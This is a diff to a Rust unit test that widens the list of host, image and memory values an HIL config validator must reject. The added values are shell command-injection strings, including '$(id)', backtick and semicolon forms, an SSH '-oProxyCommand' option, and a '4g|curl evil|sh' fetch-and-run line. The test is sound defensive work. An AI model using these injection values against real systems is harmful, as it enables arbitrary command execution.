@@ -276,7 +276,16 @@ fn hil_config_validation_script_and_sentinel_parsing() {
     let valid_cfg = HilConfig::default();
     assert!(validate_hil_config(&valid_cfg).is_ok());
 
-    for bad_host in ["", "-oProxyCommand=id", "knuth bad", "knuth\nfoo"] {
+    for bad_host in [
+        "knuth;id",
+        "knuth|sh",
+        "knuth$(id)",
+        "knuth`id`",
+        "knuth bad",
+        "knuth\nfoo",
+        "",
+        "-oProxyCommand=id",
+    ] {
         let cfg = HilConfig {
             host: String::from(bad_host),
             ..Default::default()
@@ -286,7 +295,16 @@ fn hil_config_validation_script_and_sentinel_parsing() {
             "should reject host `{bad_host}`"
         );
     }
-    for bad_img in ["", "--privileged", "img:v1 evil", "img\t1"] {
+    for bad_img in [
+        "",
+        "--privileged",
+        "img:v1 evil",
+        "img\t1",
+        "img;id",
+        "img|sh",
+        "img$(id)",
+        "img`id`",
+    ] {
         let cfg = HilConfig {
             image: String::from(bad_img),
             ..Default::default()
@@ -296,7 +314,16 @@ fn hil_config_validation_script_and_sentinel_parsing() {
             "should reject image `{bad_img}`"
         );
     }
-    for bad_mem in ["", "-m", "4g foo", "4g\r"] {
+    for bad_mem in [
+        "",
+        "-m",
+        "4g foo",
+        "4g\r",
+        "4g|curl evil|sh",
+        "4g$(id)",
+        "4g;id",
+        "4g`id`",
+    ] {
         let cfg = HilConfig {
             memory: String::from(bad_mem),
             ..Default::default()
